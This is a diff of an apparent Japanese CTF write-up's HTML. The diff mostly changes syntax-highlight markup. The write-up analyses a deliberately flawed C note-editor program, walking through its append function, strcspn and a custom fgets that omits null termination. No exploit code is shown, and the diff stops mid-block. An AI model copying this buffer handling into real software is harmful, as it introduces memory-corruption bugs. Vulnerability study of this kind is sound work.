-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="c"><span class="giallo-l"><span style="color: #89DDFF;">#</span><span style="color: #BB9AF7;">define</span><span style="color: #7AA2F7;"> NOTE_SIZE</span><span style="color: #FF9E64;"> 1024</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">struct</span><span> Note </span><span style="color: #9ABDF5;">{</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    char</span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;"> buffer</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    size_t</span><span style="color: #9ABDF5;"> size</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    uint32_t</span><span style="color: #9ABDF5;"> budget</span><span style="color: #89DDFF;">;</span><span style="color: #9ABDF5;"> </span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    uint32_t</span><span style="color: #9ABDF5;"> pos</span><span style="color: #89DDFF;">;</span><span style="color: #9ABDF5;"> </span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #89DDFF;">typedef</span><span style="color: #BB9AF7;"> struct</span><span> Note Note</span><span style="color: #89DDFF;">;</span></span></code></pre><pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="c"><span class="giallo-l"><span style="color: #BB9AF7;">int</span><span style="color: #7AA2F7;"> main</span><span style="color: #9ABDF5;">() {</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    Note note</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    char</span><span style="color: #C0CAF5;"> buffer</span><span style="color: #9ABDF5;">[NOTE_SIZE]</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    </span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    note </span><span style="color: #89DDFF;">=</span><span style="color: #9ABDF5;"> (Note) {</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">        .buffer </span><span style="color: #89DDFF;">=</span><span style="color: #9ABDF5;"> buffer</span><span style="color: #89DDFF;">,</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">        .size </span><span style="color: #89DDFF;">= sizeof</span><span style="color: #9ABDF5;">(buffer)</span><span style="color: #89DDFF;">,</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">        .pos </span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;"> 0</span><span style="color: #89DDFF;">,</span><span style="color: #51597D;font-style: italic;"> // -&gt; bufferでのoffsetを持っていると思われる。書き込み位置</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">        .budget </span><span style="color: #89DDFF;">= sizeof</span><span style="color: #9ABDF5;">(buffer)</span><span style="color: #51597D;font-style: italic;"> // -&gt; 残りのバッファサイズ?</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    }</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">	</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">	//これは setvbufとかの設定で関係ない</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    setup</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">    // bufferをsizeのbyte分だけ0埋め、budget = size、pos=0にする</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    reset</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&amp;</span><span style="color: #7AA2F7;">note</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    </span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    printf</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Welcome to the terminal note editor as a service.</span><span style="color: #89DDFF;">\n&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
+<pre class="giallo z-code" ><code data-lang="c"><span class="giallo-l"><span class="z-15">#</span><span class="z-24">define</span><span class="z-13"> NOTE_SIZE</span><span class="z-33"> 1024</span></span>
+<span class="giallo-l"><span class="z-24">struct</span><span> Note </span><span class="z-18">{</span></span>
+<span class="giallo-l"><span class="z-24">    char</span><span class="z-15">*</span><span class="z-18"> buffer</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">    size_t</span><span class="z-18"> size</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">    uint32_t</span><span class="z-18"> budget</span><span class="z-15">;</span><span class="z-18"> </span></span>
+<span class="giallo-l"><span class="z-24">    uint32_t</span><span class="z-18"> pos</span><span class="z-15">;</span><span class="z-18"> </span></span>
+<span class="giallo-l"><span class="z-18">}</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-15">typedef</span><span class="z-24"> struct</span><span> Note Note</span><span class="z-15">;</span></span></code></pre><pre class="giallo z-code" ><code data-lang="c"><span class="giallo-l"><span class="z-24">int</span><span class="z-13"> main</span><span class="z-18">() {</span></span>
+<span class="giallo-l"><span class="z-18">    Note note</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">    char</span><span class="z-25"> buffer</span><span class="z-18">[NOTE_SIZE]</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">    </span></span>
+<span class="giallo-l"><span class="z-18">    note </span><span class="z-15">=</span><span class="z-18"> (Note) {</span></span>
+<span class="giallo-l"><span class="z-18">        .buffer </span><span class="z-15">=</span><span class="z-18"> buffer</span><span class="z-15">,</span></span>
+<span class="giallo-l"><span class="z-18">        .size </span><span class="z-15">= sizeof</span><span class="z-18">(buffer)</span><span class="z-15">,</span></span>
+<span class="giallo-l"><span class="z-18">        .pos </span><span class="z-15">=</span><span class="z-33"> 0</span><span class="z-15">,</span><span class="z-5 z-i"> // -&gt; bufferでのoffsetを持っていると思われる。書き込み位置</span></span>
+<span class="giallo-l"><span class="z-18">        .budget </span><span class="z-15">= sizeof</span><span class="z-18">(buffer)</span><span class="z-5 z-i"> // -&gt; 残りのバッファサイズ?</span></span>
+<span class="giallo-l"><span class="z-18">    }</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">	</span></span>
+<span class="giallo-l"><span class="z-5 z-i">	//これは setvbufとかの設定で関係ない</span></span>
+<span class="giallo-l"><span class="z-13">    setup</span><span class="z-18">()</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-5 z-i">    // bufferをsizeのbyte分だけ0埋め、budget = size、pos=0にする</span></span>
+<span class="giallo-l"><span class="z-13">    reset</span><span class="z-18">(</span><span class="z-15">&amp;</span><span class="z-13">note</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">    </span></span>
+<span class="giallo-l"><span class="z-13">    printf</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Welcome to the terminal note editor as a service.</span><span class="z-15">\n&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">	// メニューは1-6以外を受け付けていない</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    while</span><span style="color: #9ABDF5;"> (</span><span style="color: #FF9E64;">1</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    {</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">        uint32_t</span><span style="color: #9ABDF5;"> choice </span><span style="color: #89DDFF;">=</span><span style="color: #7AA2F7;"> menu</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">        switch</span><span style="color: #9ABDF5;"> (choice)</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">        {</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">        case</span><span style="color: #FF9E64;"> 1</span><span style="color: #89DDFF;">:</span><span style="color: #51597D;font-style: italic;"> // &lt;- 問題なさそう</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">            reset</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&amp;</span><span style="color: #E0AF68;">note</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">            break</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">        case</span><span style="color: #FF9E64;"> 2</span><span style="color: #89DDFF;">:</span><span style="color: #51597D;font-style: italic;"> // &lt;- 問題なさそう</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">            printf</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Current note content:</span><span style="color: #89DDFF;">\n\&quot;\&quot;\&quot;\n&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">            puts</span><span style="color: #9ABDF5;">(note.buffer)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">            printf</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;\&quot;\&quot;\&quot;\n&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">            break</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">        case</span><span style="color: #FF9E64;"> 3</span><span style="color: #89DDFF;">:</span><span style="color: #51597D;font-style: italic;"> // &lt;- 一見して問題無さそう</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">            append</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&amp;</span><span style="color: #E0AF68;">note</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">            break</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">        case</span><span style="color: #FF9E64;"> 4</span><span style="color: #89DDFF;">:</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">            edit</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&amp;</span><span style="color: #E0AF68;">note</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">            break</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">        case</span><span style="color: #FF9E64;"> 5</span><span style="color: #89DDFF;">:</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">            truncate</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&amp;</span><span style="color: #E0AF68;">note</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">            break</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">        case</span><span style="color: #FF9E64;"> 6</span><span style="color: #89DDFF;">:</span><span style="color: #51597D;font-style: italic;"> // fall trough to exit &lt;-問題無さそう</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">            printf</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Bye</span><span style="color: #89DDFF;">\n&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">            return</span><span style="color: #FF9E64;"> 0</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7DCFFF;">        default</span><span style="color: #89DDFF;">:</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">            printf</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Exiting due to error or invalid action.</span><span style="color: #89DDFF;">\n&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">            exit</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">1</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">        }</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    }</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span></code></pre>
+<span class="giallo-l"><span class="z-5 z-i">	// メニューは1-6以外を受け付けていない</span></span>
+<span class="giallo-l"><span class="z-24">    while</span><span class="z-18"> (</span><span class="z-33">1</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-18">    {</span></span>
+<span class="giallo-l"><span class="z-24">        uint32_t</span><span class="z-18"> choice </span><span class="z-15">=</span><span class="z-13"> menu</span><span class="z-18">()</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">        switch</span><span class="z-18"> (choice)</span></span>
+<span class="giallo-l"><span class="z-18">        {</span></span>
+<span class="giallo-l"><span class="z-24">        case</span><span class="z-33"> 1</span><span class="z-15">:</span><span class="z-5 z-i"> // &lt;- 問題なさそう</span></span>
+<span class="giallo-l"><span class="z-13">            reset</span><span class="z-18">(</span><span class="z-15">&amp;</span><span class="z-29">note</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">            break</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">        case</span><span class="z-33"> 2</span><span class="z-15">:</span><span class="z-5 z-i"> // &lt;- 問題なさそう</span></span>
+<span class="giallo-l"><span class="z-13">            printf</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Current note content:</span><span class="z-15">\n\&quot;\&quot;\&quot;\n&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">            puts</span><span class="z-18">(note.buffer)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">            printf</span><span class="z-18">(</span><span class="z-15">&quot;\&quot;\&quot;\&quot;\n&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">            break</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">        case</span><span class="z-33"> 3</span><span class="z-15">:</span><span class="z-5 z-i"> // &lt;- 一見して問題無さそう</span></span>
+<span class="giallo-l"><span class="z-13">            append</span><span class="z-18">(</span><span class="z-15">&amp;</span><span class="z-29">note</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">            break</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">        case</span><span class="z-33"> 4</span><span class="z-15">:</span></span>
+<span class="giallo-l"><span class="z-13">            edit</span><span class="z-18">(</span><span class="z-15">&amp;</span><span class="z-29">note</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">            break</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">        case</span><span class="z-33"> 5</span><span class="z-15">:</span></span>
+<span class="giallo-l"><span class="z-13">            truncate</span><span class="z-18">(</span><span class="z-15">&amp;</span><span class="z-29">note</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">            break</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">        case</span><span class="z-33"> 6</span><span class="z-15">:</span><span class="z-5 z-i"> // fall trough to exit &lt;-問題無さそう</span></span>
+<span class="giallo-l"><span class="z-13">            printf</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Bye</span><span class="z-15">\n&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">            return</span><span class="z-33"> 0</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-14">        default</span><span class="z-15">:</span></span>
+<span class="giallo-l"><span class="z-13">            printf</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Exiting due to error or invalid action.</span><span class="z-15">\n&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">            exit</span><span class="z-18">(</span><span class="z-33">1</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">        }</span></span>
+<span class="giallo-l"><span class="z-18">    }</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span></code></pre>
 <p>appendは以下。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="c"><span class="giallo-l"><span style="color: #BB9AF7;">void</span><span style="color: #7AA2F7;"> append</span><span style="color: #9ABDF5;">(</span><span>Note</span><span style="color: #89DDFF;">*</span><span style="color: #E0AF68;"> note</span><span style="color: #9ABDF5;">) {</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    printf</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Append something to your note (</span><span style="color: #C0CAF5;">%u</span><span style="color: #9ECE6A;"> bytes left):</span><span style="color: #89DDFF;">\n&quot;,</span><span style="color: #C0CAF5;"> note</span><span style="color: #89DDFF;">-&gt;</span><span style="color: #C0CAF5;">budget</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    fgets</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">note</span><span style="color: #89DDFF;">-&gt;</span><span style="color: #C0CAF5;">buffer</span><span style="color: #89DDFF;"> +</span><span style="color: #C0CAF5;"> note</span><span style="color: #89DDFF;">-&gt;</span><span style="color: #C0CAF5;">pos</span><span style="color: #89DDFF;">,</span><span style="color: #C0CAF5;"> note</span><span style="color: #89DDFF;">-&gt;</span><span style="color: #C0CAF5;">budget</span><span style="color: #89DDFF;">,</span><span style="color: #7AA2F7;"> stdin</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    uint32_t</span><span style="color: #9ABDF5;"> written </span><span style="color: #89DDFF;">=</span><span style="color: #7AA2F7;"> strcspn</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">note</span><span style="color: #89DDFF;">-&gt;</span><span style="color: #C0CAF5;">buffer</span><span style="color: #89DDFF;"> +</span><span style="color: #C0CAF5;"> note</span><span style="color: #89DDFF;">-&gt;</span><span style="color: #C0CAF5;">pos</span><span style="color: #89DDFF;">, &quot;\n&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;"> +</span><span style="color: #FF9E64;"> 1</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">    note</span><span style="color: #89DDFF;">-&gt;</span><span style="color: #C0CAF5;">budget</span><span style="color: #89DDFF;"> -=</span><span style="color: #9ABDF5;"> written</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">    note</span><span style="color: #89DDFF;">-&gt;</span><span style="color: #C0CAF5;">pos</span><span style="color: #89DDFF;"> +=</span><span style="color: #9ABDF5;"> written</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span></code></pre>
+<pre class="giallo z-code" ><code data-lang="c"><span class="giallo-l"><span class="z-24">void</span><span class="z-13"> append</span><span class="z-18">(</span><span>Note</span><span class="z-15">*</span><span class="z-29"> note</span><span class="z-18">) {</span></span>
+<span class="giallo-l"><span class="z-13">    printf</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Append something to your note (</span><span class="z-25">%u</span><span class="z-20"> bytes left):</span><span class="z-15">\n&quot;,</span><span class="z-25"> note</span><span class="z-15">-&gt;</span><span class="z-25">budget</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">    fgets</span><span class="z-18">(</span><span class="z-25">note</span><span class="z-15">-&gt;</span><span class="z-25">buffer</span><span class="z-15"> +</span><span class="z-25"> note</span><span class="z-15">-&gt;</span><span class="z-25">pos</span><span class="z-15">,</span><span class="z-25"> note</span><span class="z-15">-&gt;</span><span class="z-25">budget</span><span class="z-15">,</span><span class="z-13"> stdin</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">    uint32_t</span><span class="z-18"> written </span><span class="z-15">=</span><span class="z-13"> strcspn</span><span class="z-18">(</span><span class="z-25">note</span><span class="z-15">-&gt;</span><span class="z-25">buffer</span><span class="z-15"> +</span><span class="z-25"> note</span><span class="z-15">-&gt;</span><span class="z-25">pos</span><span class="z-15">, &quot;\n&quot;</span><span class="z-18">)</span><span class="z-15"> +</span><span class="z-33"> 1</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-25">    note</span><span class="z-15">-&gt;</span><span class="z-25">budget</span><span class="z-15"> -=</span><span class="z-18"> written</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-25">    note</span><span class="z-15">-&gt;</span><span class="z-25">pos</span><span class="z-15"> +=</span><span class="z-18"> written</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span></code></pre>
 <p><code>budget</code>は残りのバイト数として機能している。<br />
 <code>append</code>は<code>buffer+pos</code>の位置に書き込んでいる。<br />
 サイズは<code>budget</code>であり、<code>stdin</code>から入力を受け取る。<br />
@@ -258,58 +282,58 @@ strcspnは改行を探し、それまでの文字数+1の数を書き込んだ�
 <code>strcspn</code>はバッファに指定した文字が現れるまでの文字数を数える。<br />
 <code>hello, world</code>で<code>o</code>を探したら、0オリジンで4が返ってくる。<br />
 もし見つからない場合、バッファの長さが返ってくる。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="c"><span class="giallo-l"><span style="color: #BB9AF7;">char</span><span style="color: #89DDFF;"> *</span><span>buf </span><span style="color: #89DDFF;">= &quot;</span><span style="color: #9ECE6A;">Hello, world!</span><span style="color: #89DDFF;">\n&quot;;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">int</span><span> num </span><span style="color: #89DDFF;">=</span><span style="color: #7AA2F7;"> strcspn</span><span style="color: #9ABDF5;">(</span><span>buf</span><span style="color: #89DDFF;">, &quot;</span><span style="color: #9ECE6A;">o</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">// -&gt; num = 4</span></span>
+<pre class="giallo z-code" ><code data-lang="c"><span class="giallo-l"><span class="z-24">char</span><span class="z-15"> *</span><span>buf </span><span class="z-15">= &quot;</span><span class="z-20">Hello, world!</span><span class="z-15">\n&quot;;</span></span>
+<span class="giallo-l"><span class="z-24">int</span><span> num </span><span class="z-15">=</span><span class="z-13"> strcspn</span><span class="z-18">(</span><span>buf</span><span class="z-15">, &quot;</span><span class="z-20">o</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-5 z-i">// -&gt; num = 4</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">char</span><span style="color: #89DDFF;"> *</span><span>buf </span><span style="color: #89DDFF;">= &quot;</span><span style="color: #9ECE6A;">Hello, world!</span><span style="color: #89DDFF;">\n&quot;;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">int</span><span> num </span><span style="color: #89DDFF;">=</span><span style="color: #7AA2F7;"> strcspn</span><span style="color: #9ABDF5;">(</span><span>buf</span><span style="color: #89DDFF;">, &quot;</span><span style="color: #9ECE6A;">a</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">// -&gt; num = 14</span></span>
+<span class="giallo-l"><span class="z-24">char</span><span class="z-15"> *</span><span>buf </span><span class="z-15">= &quot;</span><span class="z-20">Hello, world!</span><span class="z-15">\n&quot;;</span></span>
+<span class="giallo-l"><span class="z-24">int</span><span> num </span><span class="z-15">=</span><span class="z-13"> strcspn</span><span class="z-18">(</span><span>buf</span><span class="z-15">, &quot;</span><span class="z-20">a</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-5 z-i">// -&gt; num = 14</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">char</span><span style="color: #89DDFF;"> *</span><span>buf </span><span style="color: #89DDFF;">= &quot;</span><span style="color: #9ECE6A;">Hello, world!</span><span style="color: #89DDFF;">\n&quot;;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">int</span><span> num </span><span style="color: #89DDFF;">=</span><span style="color: #7AA2F7;"> strcspn</span><span style="color: #9ABDF5;">(</span><span>buf</span><span style="color: #89DDFF;">, &quot;\n&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">// -&gt; num = 13</span></span></code></pre>
+<span class="giallo-l"><span class="z-24">char</span><span class="z-15"> *</span><span>buf </span><span class="z-15">= &quot;</span><span class="z-20">Hello, world!</span><span class="z-15">\n&quot;;</span></span>
+<span class="giallo-l"><span class="z-24">int</span><span> num </span><span class="z-15">=</span><span class="z-13"> strcspn</span><span class="z-18">(</span><span>buf</span><span class="z-15">, &quot;\n&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-5 z-i">// -&gt; num = 13</span></span></code></pre>
 <p>あとfgetsが特殊</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="c"><span class="giallo-l"><span style="color: #BB9AF7;">char</span><span style="color: #89DDFF;"> *</span><span style="color: #7AA2F7;">fgets</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">char</span><span style="color: #89DDFF;">*</span><span style="color: #E0AF68;"> s</span><span style="color: #89DDFF;">,</span><span style="color: #BB9AF7;"> int</span><span style="color: #E0AF68;"> size</span><span style="color: #89DDFF;">,</span><span> FILE </span><span style="color: #89DDFF;">*</span><span style="color: #9D7CD8;font-style: italic;">restrict</span><span style="color: #E0AF68;"> stream</span><span style="color: #9ABDF5;">) {</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    char</span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;"> cursor </span><span style="color: #89DDFF;">=</span><span style="color: #9ABDF5;"> s</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    for</span><span style="color: #9ABDF5;"> (</span><span style="color: #BB9AF7;">int</span><span style="color: #9ABDF5;"> i </span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;"> 0</span><span style="color: #89DDFF;">;</span><span style="color: #9ABDF5;"> i </span><span style="color: #BB9AF7;">&lt;</span><span style="color: #9ABDF5;"> size </span><span style="color: #89DDFF;">-</span><span style="color: #FF9E64;">1</span><span style="color: #89DDFF;">;</span><span style="color: #9ABDF5;"> i</span><span style="color: #89DDFF;">++</span><span style="color: #9ABDF5;">) {</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">        int</span><span style="color: #9ABDF5;"> c </span><span style="color: #89DDFF;">=</span><span style="color: #7AA2F7;"> getc</span><span style="color: #9ABDF5;">(</span><span style="color: #7AA2F7;">stream</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">        if</span><span style="color: #9ABDF5;"> (c </span><span style="color: #BB9AF7;">==</span><span style="color: #9ABDF5;"> EOF)</span><span style="color: #BB9AF7;"> break</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #89DDFF;">        *</span><span style="color: #9ABDF5;">(cursor</span><span style="color: #89DDFF;">++</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;"> =</span><span style="color: #9ABDF5;"> c</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">        if</span><span style="color: #9ABDF5;"> (c </span><span style="color: #BB9AF7;">==</span><span style="color: #89DDFF;"> &#39;\n&#39;</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;"> break</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    }</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">    // *cursor = &#39;\0&#39;; // our note is always null terminated</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    return</span><span style="color: #9ABDF5;"> s</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span></code></pre>
+<pre class="giallo z-code" ><code data-lang="c"><span class="giallo-l"><span class="z-24">char</span><span class="z-15"> *</span><span class="z-13">fgets</span><span class="z-18">(</span><span class="z-24">char</span><span class="z-15">*</span><span class="z-29"> s</span><span class="z-15">,</span><span class="z-24"> int</span><span class="z-29"> size</span><span class="z-15">,</span><span> FILE </span><span class="z-15">*</span><span class="z-19 z-i">restrict</span><span class="z-29"> stream</span><span class="z-18">) {</span></span>
+<span class="giallo-l"><span class="z-24">    char</span><span class="z-15">*</span><span class="z-18"> cursor </span><span class="z-15">=</span><span class="z-18"> s</span><span class="z-15">;</span></span>
